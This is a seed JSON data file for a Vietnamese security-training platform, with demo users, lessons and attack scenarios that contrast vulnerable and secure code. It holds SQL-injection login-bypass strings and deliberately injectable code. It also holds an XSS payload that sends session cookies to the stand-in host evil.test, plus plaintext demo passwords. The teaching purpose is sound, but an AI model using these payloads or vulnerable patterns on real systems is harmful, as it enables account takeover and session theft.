@@ -1,0 +1,1378 @@
+{
+  "users": [
+    {
+      "id": 1,
+      "code": "AD001",
+      "name": "Quản trị Hệ thống",
+      "email": "admin@securelearn.edu.vn",
+      "password": "Admin@2026!",
+      "role": "admin",
+      "department": "Trung tâm An toàn thông tin",
+      "status": "active",
+      "mfaEnabled": true,
+      "completedLessonIds": [],
+      "createdAt": "2026-09-01T08:00:00Z"
+    },
+    {
+      "id": 2,
+      "code": "GV101",
+      "name": "TS. Nguyễn Quang Minh",
+      "email": "gv.minh@tlu.edu.vn",
+      "password": "Teacher@2026!",
+      "role": "teacher",
+      "department": "Khoa CNTT – Bộ môn An toàn thông tin",
+      "status": "active",
+      "mfaEnabled": true,
+      "completedLessonIds": [],
+      "createdAt": "2026-09-02T08:30:00Z"
+    },
+    {
+      "id": 3,
+      "code": "GV102",
+      "name": "ThS. Lê Thu Hương",
+      "email": "gv.huong@tlu.edu.vn",
+      "password": "Teacher@2026!",
+      "role": "teacher",
+      "department": "Khoa CNTT – Bảo mật Ứng dụng Web",
+      "status": "active",
+      "mfaEnabled": false,
+      "completedLessonIds": [],
+      "createdAt": "2026-09-03T09:00:00Z"
+    },
+    {
+      "id": 4,
+      "code": "2551271124",
+      "name": "TRẦN XUÂN BÁCH",
+      "email": "2551271124@e.tlu.edu.vn",
+      "password": "Student@2026!",
+      "role": "student",
+      "department": "Lớp 67CNTT-ATTT",
+      "status": "active",
+      "mfaEnabled": true,
+      "completedLessonIds": [1, 2, 3, 5],
+      "createdAt": "2026-09-05T07:45:00Z"
+    },
+    {
+      "id": 5,
+      "code": "2551271125",
+      "name": "Nguyễn Minh Khôi",
+      "email": "khoi.nm@e.tlu.edu.vn",
+      "password": "Student@2026!",
+      "role": "student",
+      "department": "Lớp 67CNTT-ATTT",
+      "status": "active",
+      "mfaEnabled": false,
+      "completedLessonIds": [1, 2, 4, 6],
+      "createdAt": "2026-09-05T08:00:00Z"
+    },
+    {
+      "id": 6,
+      "code": "2551271126",
+      "name": "Lê Hoàng Nam",
+      "email": "nam.lh@e.tlu.edu.vn",
+      "password": "Student@2026!",
+      "role": "student",
+      "department": "Lớp 67CNTT-ATTT",
+      "status": "active",
+      "mfaEnabled": true,
+      "completedLessonIds": [1, 2, 3, 4, 5, 7],
+      "createdAt": "2026-09-05T08:15:00Z"
+    },
+    {
+      "id": 7,
+      "code": "2551271127",
+      "name": "Phạm Thảo Vy",
+      "email": "vy.pt@e.tlu.edu.vn",
+      "password": "Student@2026!",
+      "role": "student",
+      "department": "Lớp 67CNTT-ATTT",
+      "status": "active",
+      "mfaEnabled": false,
+      "completedLessonIds": [1, 2],
+      "createdAt": "2026-09-06T09:10:00Z"
+    },
+    {
+      "id": 8,
+      "code": "2551271199",
+      "name": "Đỗ Văn Khóa (Demo Disabled)",
+      "email": "khoa.dv@e.tlu.edu.vn",
+      "password": "Student@2026!",
+      "role": "student",
+      "department": "Lớp 67CNTT-ATTT",
+      "status": "disabled",
+      "mfaEnabled": false,
+      "completedLessonIds": [],
+      "createdAt": "2026-09-07T10:00:00Z"
+    }
+  ],
+  "courses": [
+    {
+      "id": 1,
+      "code": "CSE301",
+      "title": "An toàn thông tin cơ bản",
+      "description": "Trang bị nền tảng tam giác CIA, mật mã học, xác thực người dùng, nhận thức chống lừa đảo và phòng thủ hệ thống.",
+      "level": "Cơ bản",
+      "credits": 3,
+      "instructorId": 2,
+      "status": "active",
+      "createdAt": "2026-09-01T08:00:00Z"
+    },
+    {
+      "id": 2,
+      "code": "CSE312",
+      "title": "Bảo mật ứng dụng Web (OWASP Top 10)",
+      "description": "Phân tích và phòng chống thực chiến các lỗ hổng web phổ biến: SQL Injection, XSS, CSRF, Broken Authentication.",
+      "level": "Trung bình",
+      "credits": 3,
+      "instructorId": 3,
+      "status": "active",
+      "createdAt": "2026-09-02T08:00:00Z"
+    },
+    {
+      "id": 3,
+      "code": "CSE325",
+      "title": "Mật mã học ứng dụng & Xác thực hiện đại",
+      "description": "Chuyên sâu mã hóa đối xứng AES, bất đối xứng RSA/ECC, chữ ký số PKI, hàm băm SHA-256 và xác thực đa yếu tố FIDO2.",
+      "level": "Nâng cao",
+      "credits": 2,
+      "instructorId": 2,
+      "status": "active",
+      "createdAt": "2026-09-03T08:00:00Z"
+    }
+  ],
+  "chapters": [
+    {
+      "id": 1,
+      "courseId": 1,
+      "order": 1,
+      "title": "Chương 1: Tổng quan An toàn thông tin & Tam giác CIA",
+      "topic": "Nền tảng",
+      "summary": "Khái niệm tài sản thông tin, mối đe dọa, lỗ hổng, rủi ro và 3 thuộc tính cốt lõi Bí mật – Toàn vẹn – Sẵn sàng.",
+      "status": "active"
+    },
+    {
+      "id": 2,
+      "courseId": 3,
+      "order": 2,
+      "title": "Chương 2: Mã hóa đối xứng, Bất đối xứng & Chữ ký số",
+      "topic": "Mật mã học",
+      "summary": "So sánh AES và RSA, cơ chế trao đổi khóa công khai và ứng dụng chữ ký số chống giả mạo thông điệp.",
+      "status": "active"
+    },
+    {
+      "id": 3,
+      "courseId": 3,
+      "order": 3,
+      "title": "Chương 3: Hàm băm mật mã, Mật khẩu & Xác thực đa yếu tố",
+      "topic": "Xác thực",
+      "summary": "SHA-256, hiệu ứng tuyết lở, Salting chống Rainbow Table, đo Entropy mật khẩu và ma trận MFA.",
+      "status": "active"
+    },
+    {
+      "id": 4,
+      "courseId": 2,
+      "order": 4,
+      "title": "Chương 4: Tấn công ứng dụng Web (SQL Injection, XSS, CSRF)",
+      "topic": "Tấn công Web",
+      "summary": "Cơ chế khai thác và lập trình phòng thủ chuẩn với Prepared Statements, Output Encoding và Anti-CSRF Token.",
+      "status": "active"
+    },
+    {
+      "id": 5,
+      "courseId": 1,
+      "order": 5,
+      "title": "Chương 5: Phishing, Brute-Force & Kỹ thuật xã hội",
+      "topic": "Nhận thức",
+      "summary": "Nhận diện email/URL lừa đảo, tệp đính kèm nguy hiểm, giả mạo danh tính và chống dò quét mật khẩu.",
+      "status": "active"
+    },
+    {
+      "id": 6,
+      "courseId": 1,
+      "order": 6,
+      "title": "Chương 6: Phòng thủ chiều sâu & Quy trình Ứng phó sự cố",
+      "topic": "Phòng thủ",
+      "summary": "Nguyên tắc Đặc quyền tối thiểu, Zero Trust, sao lưu 3-2-1 và 6 bước ứng phó sự cố PICERL.",
+      "status": "active"
+    }
+  ],
+  "lessons": [
+    {
+      "id": 1,
+      "chapterId": 1,
+      "title": "Bài 1.1: Tam giác CIA & Các mối đe dọa hiện đại",
+      "duration": "20 phút",
+      "level": "Cơ bản",
+      "status": "published",
+      "summary": "Hiểu 3 thuộc tính cốt lõi của dữ liệu và phân biệt Lỗ hổng (Vulnerability), Mối đe dọa (Threat) và Rủi ro (Risk).",
+      "keyPoints": [
+        "Bí mật (Confidentiality): Chỉ người được phép mới đọc được dữ liệu (dùng mã hóa, phân quyền).",
+        "Toàn vẹn (Integrity): Dữ liệu không bị sửa đổi trái phép (dùng hàm băm, chữ ký số).",
+        "Sẵn sàng (Availability): Hệ thống luôn phục vụ khi cần (dùng sao lưu, chống DDoS)."
+      ],
+      "example": "Khi Ransomware mã hóa máy chủ bệnh viện, hệ thống bị tấn công vào tính Sẵn sàng (và có thể cả Bí mật nếu dữ liệu bị đánh cắp tống tiền)."
+    },
+    {
+      "id": 2,
+      "chapterId": 2,
+      "title": "Bài 2.1: Mã hóa đối xứng (Caesar, AES) vs Bất đối xứng (RSA)",
+      "duration": "30 phút",
+      "level": "Cơ bản",
+      "status": "published",
+      "summary": "So sánh tốc độ, cách quản lý khóa và lý do HTTPS kết hợp cả hai cơ chế trong mã hóa lai (Hybrid Encryption).",
+      "keyPoints": [
+        "Đối xứng dùng chung 1 khóa bí mật: rất nhanh nhưng khó trao đổi khóa qua mạng không an toàn.",
+        "Bất đối xứng dùng cặp Public/Private Key: giải quyết bài toán trao đổi khóa nhưng chậm hơn nhiều.",
+        "Trong thực tế (TLS/HTTPS), RSA/ECDH trao đổi khóa phiên AES, sau đó AES mã hóa toàn bộ dữ liệu."
+      ],
+      "example": "Khóa công khai giống ổ khóa mở sẵn ai cũng khóa hộp được; chỉ chủ nhân giữ Khóa bí mật mới mở được hộp."
+    },
+    {
+      "id": 3,
+      "chapterId": 2,
+      "title": "Bài 2.2: Chữ ký số & Chứng chỉ số PKI",
+      "duration": "25 phút",
+      "level": "Trung bình",
+      "status": "published",
+      "summary": "Cơ chế ký lên giá trị băm bằng Private Key giúp đảm bảo tính toàn vẹn, xác thực danh tính và chống chối bỏ.",
+      "keyPoints": [
+        "Người gửi băm thông điệp → mã hóa chuỗi băm bằng Private Key tạo ra Chữ ký số.",
+        "Người nhận dùng Public Key của người gửi để kiểm chứng chữ ký khớp với mã băm hiện tại.",
+        "Chỉ cần sửa 1 dấu chấm trong văn bản, bước xác minh chữ ký sẽ thất bại ngay lập tức."
+      ],
+      "example": "Ứng dụng trong hóa đơn điện tử, ký cam kết Git (GPG Signed Commit) và chứng chỉ SSL/TLS của website."
+    },
+    {
+      "id": 4,
+      "chapterId": 3,
+      "title": "Bài 3.1: Hàm băm SHA-256, Hiệu ứng tuyết lở & Salt",
+      "duration": "25 phút",
+      "level": "Trung bình",
+      "status": "published",
+      "summary": "Tại sao không lưu mật khẩu dạng văn bản thuần hoặc mã hóa hai chiều, và cách Salt vô hiệu hóa Rainbow Table.",
+      "keyPoints": [
+        "Hàm băm là phép biến đổi một chiều: từ mã băm không thể tính ngược lại mật khẩu gốc.",
+        "Hiệu ứng tuyết lở: thay đổi 1 ký tự làm biến đổi ~50% số bit đầu ra.",
+        "Salt ngẫu nhiên cho từng tài khoản khiến hai người dùng trùng mật khẩu vẫn có mã băm hoàn toàn khác nhau."
+      ],
+      "example": "Luôn chọn bcrypt, scrypt hoặc Argon2id để băm mật khẩu thay vì MD5/SHA-1."
+    },
+    {
+      "id": 5,
+      "chapterId": 3,
+      "title": "Bài 3.2: Xây dựng Mật khẩu mạnh & Ma trận Xác thực MFA",
+      "duration": "20 phút",
+      "level": "Cơ bản",
+      "status": "published",
+      "summary": "Đánh giá độ mạnh mật khẩu theo chuẩn NIST SP 800-63B và chọn tổ hợp xác thực đa yếu tố chống Phishing.",
+      "keyPoints": [
+        "Độ dài (≥ 12 ký tự) hoặc cụm từ mật khẩu (Passphrase) quan trọng hơn quy tắc phức tạp khó nhớ.",
+        "MFA kết hợp ít nhất 2 yếu tố độc lập: Biết (Password) + Có (TOTP/FIDO2) + Sinh trắc.",
+        "Khóa cứng FIDO2/Passkey chống được trang web Phishing giả mạo, còn SMS OTP vẫn có nguy cơ bị lừa nhập hoặc SIM Swap."
+      ],
+      "example": "Cụm từ 'CaPheSuaDa#2026!HaNoi' đạt > 110 bits entropy, vượt xa mật khẩu ngắn 'P@ss1234'."
+    },
+    {
+      "id": 6,
+      "chapterId": 4,
+      "title": "Bài 4.1: Giải phẫu lỗ hổng SQL Injection & Prepared Statements",
+      "duration": "35 phút",
+      "level": "Trung bình",
+      "status": "published",
+      "summary": "Hiểu vì sao nối chuỗi SQL trực tiếp cho phép kẻ tấn công vượt qua đăng nhập và cách tham số hóa triệt tiêu lỗ hổng.",
+      "keyPoints": [
+        "Lỗi gốc rễ: trộn lẫn mã lệnh điều khiển SQL và dữ liệu đầu vào của người dùng.",
+        "Payload kinh điển: ' OR '1'='1 -- làm mệnh đề WHERE luôn đúng.",
+        "Prepared Statement tách hoàn toàn cấu trúc câu lệnh SQL và giá trị tham số."
+      ],
+      "example": "Thay vì \"WHERE user='\" + u + \"'\", luôn dùng \"WHERE user = ?\" kèm mảng tham số."
+    },
+    {
+      "id": 7,
+      "chapterId": 4,
+      "title": "Bài 4.2: Phòng chống Cross-Site Scripting (XSS) & CSRF",
+      "duration": "30 phút",
+      "level": "Trung bình",
+      "status": "published",
+      "summary": "Ngăn chặn chèn mã JavaScript độc hại trên trình duyệt người dùng và bảo vệ phiên đăng nhập trước yêu cầu giả mạo.",
+      "keyPoints": [
+        "Escape HTML (&lt;, &gt;, &quot;) trước khi đưa dữ liệu người dùng vào DOM.",
+        "Cấu hình Content-Security-Policy (CSP) và cờ Cookie HttpOnly, Secure, SameSite.",
+        "Sinh Anti-CSRF Token ngẫu nhiên cho mọi biểu mẫu thay đổi trạng thái."
+      ],
+      "example": "Trong chính dự án SecureLearn, mọi payload XSS mô phỏng đều được đi qua hàm escapeHtml()."
+    },
+    {
+      "id": 8,
+      "chapterId": 5,
+      "title": "Bài 5.1: Nhận diện Email Phishing, Typosquatting & Tệp độc hại",
+      "duration": "25 phút",
+      "level": "Cơ bản",
+      "status": "published",
+      "summary": "5 bước soi kiểm nhanh một email hoặc tin nhắn đáng ngờ trước khi bấm liên kết hay mở tệp đính kèm.",
+      "keyPoints": [
+        "Kiểm tra tên miền thật sau ký tự @, cẩn thận các tên miền gần giống (tlu-edu.tk, vietcombank-verify.xyz).",
+        "Soi URL đích thật trước khi bấm; chữ hiển thị có thể hoàn toàn khác đường dẫn thật.",
+        "Cảnh giác giọng điệu đe dọa khẩn cấp ('khóa sau 30 phút') hoặc mồi nhử trúng thưởng."
+      ],
+      "example": "Tệp 'Hoa_don_thang12.pdf.exe' thực chất là chương trình thực thi Windows (.exe), không phải file PDF."
+    },
+    {
+      "id": 9,
+      "chapterId": 5,
+      "title": "Bài 5.2: Tấn công Brute-Force, Credential Stuffing & Rate-Limiting",
+      "duration": "20 phút",
+      "level": "Cơ bản",
+      "status": "published",
+      "summary": "Cách kẻ tấn công tự động thử hàng nghìn mật khẩu mỗi phút và biện pháp khóa tạm, giới hạn tốc độ truy cập.",
+      "keyPoints": [
+        "Không dùng chung 1 mật khẩu cho nhiều website để tránh Credential Stuffing.",
+        "Giới hạn số lần đăng nhập sai (Rate-Limit / Account Lockout tạm thời theo độ trễ tăng dần).",
+        "Ghi nhật ký cảnh báo khi phát hiện hàng loạt yêu cầu đăng nhập thất bại từ cùng một IP."
+      ],
+      "example": "Form đăng nhập của SecureLearn mô phỏng khóa tạm 15 giây sau 5 lần nhập sai liên tiếp."
+    },
+    {
+      "id": 10,
+      "chapterId": 6,
+      "title": "Bài 6.1: Phòng thủ chiều sâu & 6 bước Ứng phó sự cố PICERL",
+      "duration": "30 phút",
+      "level": "Nâng cao",
+      "status": "published",
+      "summary": "Xây dựng nhiều lớp bảo vệ độc lập và quy trình chuẩn khi hệ thống hoặc tài khoản cá nhân gặp sự cố bảo mật.",
+      "keyPoints": [
+        "Defense in Depth: kết hợp tường lửa, xác thực mạnh, mã hóa, vá lỗi và đào tạo con người.",
+        "Quy trình PICERL: Chuẩn bị → Nhận diện → Cô lập → Diệt trừ → Khôi phục → Rút kinh nghiệm.",
+        "Sao lưu dữ liệu 3-2-1 giúp khôi phục hệ thống ngay cả khi bị Ransomware tấn công."
+      ],
+      "example": "Khi phát hiện tài khoản bị lộ, bước đầu tiên là Cô lập (đổi mật khẩu, thu hồi phiên, bật 2FA) trước khi kiểm tra nhật ký."
+    }
+  ],
+  "attackScenarios": [
+    {
+      "id": 1,
+      "type": "SQL Injection",
+      "title": "Chiếm quyền form đăng nhập bằng SQL Injection",
+      "difficulty": "Cơ bản",
+      "chapterId": 4,
+      "isVisitorPreview": false,
+      "status": "active",
+      "summary": "Minh họa cách chuỗi đầu vào độc hại thay đổi logic câu lệnh SQL ghép chuỗi để đăng nhập tài khoản quản trị mà không cần biết mật khẩu.",
+      "samplePayloads": [
+        { "label": "Vượt đăng nhập cơ bản", "value": "' OR '1'='1' --" },
+        { "label": "Chiếm quyền tài khoản admin", "value": "admin' --" },
+        { "label": "Đầu vào hợp lệ bình thường", "value": "2551271124@e.tlu.edu.vn" }
+      ],
+      "vulnerableCode": "const sql = \"SELECT * FROM users WHERE email='\" + email + \"' AND pass='\" + pass + \"'\";\nconst user = db.query(sql);",
+      "secureCode": "const sql = \"SELECT * FROM users WHERE email = ? AND pass_hash = ?\";\nconst user = db.execute(sql, [email, hashPassword(pass)]);",
+      "steps": [
+        {
+          "stepNumber": 1,
+          "phase": "Gửi Payload",
+          "fromNode": "attacker",
+          "toNode": "client",
+          "title": "Kẻ tấn công nhập chuỗi SQL độc hại vào ô Tài khoản",
+          "attackDetail": "Thay vì nhập email hợp lệ, kẻ tấn công nhập payload: ' OR '1'='1' -- vào biểu mẫu đăng nhập.",
+          "vulnerableOutcome": "Trình duyệt gửi nguyên chuỗi đầu vào tới máy chủ mà không gặp cảnh báo hay kiểm tra.",
+          "defenseControl": "Kiểm tra định dạng đầu vào (Allowlist Email Validation) ở cả Client và Server.",
+          "defendedOutcome": "Hệ thống phát hiện ký tự nháy đơn và định dạng không phải email hợp lệ, chặn ngay yêu cầu.",
+          "httpOrSqlLog": "POST /login HTTP/1.1 | body: email=' OR '1'='1' --&pass=anything"
+        },
+        {
+          "stepNumber": 2,
+          "phase": "Ghép chuỗi truy vấn",
+          "fromNode": "client",
+          "toNode": "server",
+          "title": "Máy chủ ứng dụng ghép trực tiếp chuỗi vào câu lệnh SQL",
+          "attackDetail": "Backend nối chuỗi thô khiến dấu '--' biến phần kiểm tra mật khẩu thành chú thích bị bỏ qua.",
+          "vulnerableOutcome": "Câu lệnh thực thi trở thành: SELECT * FROM users WHERE email='' OR '1'='1' --' AND pass='...'",
+          "defenseControl": "Sử dụng Prepared Statement (Truy vấn tham số hóa) thay cho ghép chuỗi.",
+          "defendedOutcome": "Trình điều khiển CSDL giữ nguyên cấu trúc SQL và chỉ gán payload làm giá trị chuỗi cần tìm.",
+          "httpOrSqlLog": "[SQL] SELECT * FROM users WHERE email='' OR '1'='1' --'"
+        },
+        {
+          "stepNumber": 3,
+          "phase": "Thực thi CSDL",
+          "fromNode": "server",
+          "toNode": "database",
+          "title": "Cơ sở dữ liệu đánh giá điều kiện '1'='1' luôn ĐÚNG",
+          "attackDetail": "Biểu thức logic luôn đúng khiến CSDL trả về bản ghi đầu tiên trong bảng users (thường là Admin).",
+          "vulnerableOutcome": "CSDL trả về bản ghi { id: 1, role: 'admin', name: 'Quản trị Hệ thống' }!",
+          "defenseControl": "Prepared Statement + Tài khoản CSDL tuân thủ đặc quyền tối thiểu.",
+          "defendedOutcome": "CSDL tìm đúng người dùng có email bằng chuỗi \"' OR '1'='1' --\" → trả về 0 bản ghi (NULL).",
+          "httpOrSqlLog": "[DB] Vulnerable: 1 row returned (admin) | Defended: 0 rows returned"
+        },
+        {
+          "stepNumber": 4,
+          "phase": "Chiếm phiên / Chặn đứng",
+          "fromNode": "database",
+          "toNode": "attacker",
+          "title": "Kết quả phiên đăng nhập và bài học phòng thủ",
+          "attackDetail": "Ứng dụng cấp Session Cookie quyền Admin cho kẻ tấn công mà không cần mật khẩu.",
+          "vulnerableOutcome": "THẤT BẠI BẢO MẬT: Kẻ tấn công toàn quyền truy cập hệ thống và xuất dữ liệu sinh viên.",
+          "defenseControl": "Trả về thông báo lỗi chung chung 'Sai tài khoản hoặc mật khẩu' và ghi log cảnh báo WAF.",
+          "defendedOutcome": "AN TOÀN: Tấn công bị vô hiệu hóa hoàn toàn, IP đáng ngờ được ghi nhận vào nhật ký bảo mật.",
+          "httpOrSqlLog": "[RESULT] Vulnerable: 200 OK Set-Cookie: admin_sess | Defended: 401 Unauthorized"
+        }
+      ],
+      "recommendedDefenses": [
+        "Bắt buộc dùng Prepared Statements / Parameterized Queries hoặc ORM an toàn.",
+        "Áp dụng kiểm tra đầu vào theo danh sách cho phép (Input Validation Allowlist).",
+        "Cấu hình tài khoản kết nối CSDL theo nguyên tắc Đặc quyền tối thiểu (Least Privilege).",
+        "Bật tường lửa ứng dụng Web (WAF) và không hiển thị chi tiết lỗi SQL ra giao diện."
+      ]
+    },
+    {
+      "id": 2,
+      "type": "Phishing",
+      "title": "Email giả mạo Ngân hàng / Phòng Đào tạo đánh cắp OTP",
+      "difficulty": "Cơ bản",
+      "chapterId": 5,
+      "isVisitorPreview": true,
+      "status": "active",
+      "summary": "Diễn hoạt kịch bản kẻ tấn công gửi email giả mạo với tên miền gần giống (typosquatting) dụ sinh viên nhập mật khẩu và mã OTP.",
+      "samplePayloads": [
+        { "label": "Email giả mạo Phòng Đào tạo", "value": "From: daotao@tlu-edu-verify.tk | Link: http://tlu-login-check.tk" },
+        { "label": "Email giả mạo Ngân hàng", "value": "From: security@vcb-alert.xyz | Link: http://vcb-otp-confirm.xyz" },
+        { "label": "Email chính thống nhà trường", "value": "From: daotao@tlu.edu.vn | Link: https://sinhvien.tlu.edu.vn" }
+      ],
+      "vulnerableCode": "// Không cấu hình SPF/DKIM/DMARC cho tên miền\n// Người dùng bấm link vội vàng và dùng SMS OTP thông thường",
+      "secureCode": "// DNS Records: SPF + DKIM + DMARC (p=reject)\n// Đào tạo nhận thức + Bắt buộc xác thực FIDO2 / Passkey gắn tên miền",
+      "steps": [
+        {
+          "stepNumber": 1,
+          "phase": "Gửi mồi nhử",
+          "fromNode": "attacker",
+          "toNode": "client",
+          "title": "Kẻ tấn công gửi email khẩn cấp từ tên miền giả mạo",
+          "attackDetail": "Email có tiêu đề '[KHẨN] Học bổng / Tài khoản sắp bị hủy sau 30 phút' gửi từ domain gần giống .tk.",
+          "vulnerableOutcome": "Hộp thư không lọc được email giả mạo, hiển thị ngay trong Hộp thư đến với tên hiển thị đáng tin.",
+          "defenseControl": "Triển khai bộ lọc email SPF, DKIM, DMARC (p=reject) và gắn nhãn [Email ngoài tổ chức].",
+          "defendedOutcome": "Cổng lọc email phát hiện sai chữ ký tên miền và tự động chặn/đưa vào thư mục Rác kèm cảnh báo đỏ.",
+          "httpOrSqlLog": "SMTP MAIL FROM: <alert@tlu-edu-verify.tk> | DMARC=FAIL"
+        },
+        {
+          "stepNumber": 2,
+          "phase": "Dụ bấm liên kết",
+          "fromNode": "client",
+          "toNode": "server",
+          "title": "Nạn nhân bấm vào liên kết dẫn tới trang đăng nhập giả",
+          "attackDetail": "Trang web giả sao chép y hệt giao diện thật nhưng thanh địa chỉ là http://tlu-login-check.tk.",
+          "vulnerableOutcome": "Nạn nhân không soi kỹ URL, nhập email trường và mật khẩu vào trang giả mạo.",
+          "defenseControl": "Soi URL đích trước khi bấm, dùng Trình quản lý mật khẩu (không tự điền vào domain lạ).",
+          "defendedOutcome": "Người dùng và trình quản lý mật khẩu nhận ra sai tên miền chính thống nên dừng thao tác ngay.",
+          "httpOrSqlLog": "GET http://tlu-login-check.tk/portal-login (Spoofed UI)"
+        },
+        {
+          "stepNumber": 3,
+          "phase": "Thu thập OTP",
+          "fromNode": "server",
+          "toNode": "attacker",
+          "title": "Kẻ tấn công chuyển tiếp thông tin & lấy mã OTP theo thời gian thực",
+          "attackDetail": "Máy chủ giả chuyển mật khẩu lên hệ thống thật và yêu cầu nạn nhân nhập thêm mã OTP 6 số.",
+          "vulnerableOutcome": "Nạn nhân nhập mã SMS OTP → kẻ tấn công chiếm trọn quyền kiểm soát tài khoản thật!",
+          "defenseControl": "Sử dụng xác thực FIDO2 / Passkey (WebAuthn) kiểm chứng chặt chẽ nguồn gốc tên miền.",
+          "defendedOutcome": "Khóa FIDO2 từ chối ký xác thực vì tên miền tlu-login-check.tk không khớp tlu.edu.vn.",
+          "httpOrSqlLog": "[PHISH] Captured creds + OTP | [FIDO2] Origin mismatch → Aborted"
+        },
+        {
+          "stepNumber": 4,
+          "phase": "Báo cáo & Phòng thủ",
+          "fromNode": "client",
+          "toNode": "waf",
+          "title": "Ứng phó sự cố và bảo vệ cộng đồng",
+          "attackDetail": "Nếu không báo cáo, kẻ tấn công tiếp tục dùng tài khoản bị chiếm để lừa bạn bè trong lớp.",
+          "vulnerableOutcome": "Tài khoản bị đổi mật khẩu khôi phục và phát tán tiếp thư lừa đảo.",
+          "defenseControl": "Báo cáo email Phishing cho IT, đổi mật khẩu ngay và thu hồi mọi phiên đăng nhập cũ.",
+          "defendedOutcome": "Tên miền giả bị đưa vào danh sách chặn toàn trường trong vòng vài phút.",
+          "httpOrSqlLog": "[SOC] Domain tlu-login-check.tk blocklisted | User sessions revoked"
+        }
+      ],
+      "recommendedDefenses": [
+        "Cấu hình đầy đủ bản ghi xác thực email SPF, DKIM và DMARC mức từ chối (p=reject).",
+        "Nâng cấp xác thực 2 lớp từ SMS OTP lên ứng dụng TOTP hoặc khóa FIDO2/Passkey.",
+        "Rèn thói quen kiểm tra tên miền gốc, không nhập mật khẩu từ liên kết trong email khẩn cấp.",
+        "Sử dụng Password Manager để tự động phát hiện trang web sai tên miền."
+      ]
+    },
+    {
+      "id": 3,
+      "type": "Brute-Force",
+      "title": "Tấn công Brute-Force dò mật khẩu cổng quản trị",
+      "difficulty": "Cơ bản",
+      "chapterId": 5,
+      "isVisitorPreview": true,
+      "status": "active",
+      "summary": "Mô phỏng công cụ tự động gửi hàng trăm yêu cầu thử mật khẩu phổ biến vào trang đăng nhập và cơ chế Rate-Limit / khóa tạm bảo vệ.",
+      "samplePayloads": [
+        { "label": "Từ điển mật khẩu yếu phổ biến", "value": "123456, password, admin123, qwerty, 12345678" },
+        { "label": "Thử theo năm sinh + tên", "value": "admin2024, admin2025, admin2026" },
+        { "label": "Đăng nhập hợp lệ 1 lần", "value": "Admin@2026! (1 request)" }
+      ],
+      "vulnerableCode": "app.post('/login', (req, res) => {\n  // Không giới hạn số lần thử, không độ trễ, cho phép mật khẩu yếu\n  return verifyPassword(req.body);\n});",
+      "secureCode": "app.post('/login', rateLimiter({ max: 5, windowMs: 60000 }), (req, res) => {\n  if (isLocked(req.body.email)) return res.status(429).send('Tạm khóa 15 phút');\n  return verifyWithArgon2AndMFA(req.body);\n});",
+      "steps": [
+        {
+          "stepNumber": 1,
+          "phase": "Trinh sát",
+          "fromNode": "attacker",
+          "toNode": "server",
+          "title": "Kẻ tấn công xác định endpoint đăng nhập & email mục tiêu",
+          "attackDetail": "Gửi yêu cầu thăm dò tài khoản admin@securelearn.edu.vn và chuẩn bị danh sách 10.000 mật khẩu phổ biến.",
+          "vulnerableOutcome": "Hệ thống trả về lỗi chi tiết 'Email tồn tại nhưng sai mật khẩu', giúp xác nhận tài khoản hợp lệ.",
+          "defenseControl": "Trả thông báo lỗi đồng nhất 'Email hoặc mật khẩu không đúng' (chống User Enumeration).",
+          "defendedOutcome": "Kẻ tấn công không thể xác định chắc chắn email nào tồn tại trong hệ thống.",
+          "httpOrSqlLog": "POST /api/login | Attempt #1..#3 from IP 203.0.113.45"
+        },
+        {
+          "stepNumber": 2,
+          "phase": "Dò mật khẩu tốc độ cao",
+          "fromNode": "attacker",
+          "toNode": "waf",
+          "title": "Script tự động bắn 50 yêu cầu/giây thử từng mật khẩu",
+          "attackDetail": "Gửi liên tiếp: admin123 → 12345678 → password2026 → Admin@123...",
+          "vulnerableOutcome": "Máy chủ xử lý tất cả yêu cầu không giới hạn, không có độ trễ hay CAPTCHA.",
+          "defenseControl": "Áp dụng Rate-Limiting theo IP & tài khoản (tối đa 5 lần/phút) kèm độ trễ tăng dần.",
+          "defendedOutcome": "Từ lần thử thứ 6, tường lửa/API trả về HTTP 429 Too Many Requests và khóa tạm tài khoản.",
+          "httpOrSqlLog": "HTTP 429 Too Many Requests | Retry-After: 900s (Blocked IP 203.0.113.45)"
+        },
+        {
+          "stepNumber": 3,
+          "phase": "Khai thác mật khẩu yếu",
+          "fromNode": "server",
+          "toNode": "database",
+          "title": "Tìm trúng mật khẩu yếu hoặc bị chặn bởi Chính sách Mật khẩu + MFA",
+          "attackDetail": "Nếu quản trị viên đặt mật khẩu ngắn/phổ biến, script tìm ra sau chưa đầy 30 giây.",
+          "vulnerableOutcome": "THẤT BẠI: Đăng nhập thành công vào trang quản trị sau lần thử thứ 412.",
+          "defenseControl": "Chính sách mật khẩu ≥ 12 ký tự (Entropy > 70 bit) + Bắt buộc 2FA/TOTP cho quản trị.",
+          "defendedOutcome": "AN TOÀN: Mật khẩu mạnh không có trong từ điển và dù lộ vẫn bị chặn tại bước xác thực 2FA.",
+          "httpOrSqlLog": "[AUTH] Vulnerable: Login OK (#412) | Defended: Account Locked + MFA Required"
+        }
+      ],
+      "recommendedDefenses": [
+        "Triển khai Rate-Limiting (HTTP 429) theo cả IP nguồn lẫn tên tài khoản.",
+        "Khóa tạm tài khoản có độ trễ lũy tiến (Exponential Backoff) và cảnh báo qua email chủ tài khoản.",
+        "Áp dụng Chính sách mật khẩu mạnh (≥ 12 ký tự, cấm mật khẩu phổ biến) và bắt buộc MFA.",
+        "Dùng hàm băm chậm có Salt (Argon2id/bcrypt) để tăng chi phí dò mật khẩu."
+      ]
+    },
+    {
+      "id": 4,
+      "type": "XSS",
+      "title": "Stored XSS chèn mã JavaScript đánh cắp Session Cookie",
+      "difficulty": "Trung bình",
+      "chapterId": 4,
+      "isVisitorPreview": false,
+      "status": "active",
+      "summary": "Minh họa cách bình luận chứa thẻ <script> bị lưu vào CSDL và tự động chạy trên trình duyệt của mọi sinh viên/giảng viên xem trang.",
+      "samplePayloads": [
+        { "label": "Chèn thẻ Script cơ bản", "value": "<script>fetch('https://evil.test/?c='+document.cookie)</script>" },
+        { "label": "Chèn qua sự kiện ảnh lỗi", "value": "<img src=x onerror=\"alert('XSS')\">" },
+        { "label": "Bình luận an toàn bình thường", "value": "Bài giảng rất dễ hiểu, cảm ơn thầy cô!" }
+      ],
+      "vulnerableCode": "// Chèn trực tiếp chuỗi người dùng vào innerHTML:\ncommentBox.innerHTML = comment.content;",
+      "secureCode": "// Dùng textContent hoặc escapeHtml() + Header CSP + HttpOnly Cookie:\ncommentBox.textContent = comment.content;\n// Header: Content-Security-Policy: default-src 'self'",
+      "steps": [
+        {
+          "stepNumber": 1,
+          "phase": "Gửi mã độc",
+          "fromNode": "attacker",
+          "toNode": "server",
+          "title": "Kẻ tấn công đăng bình luận chứa mã JavaScript độc hại",
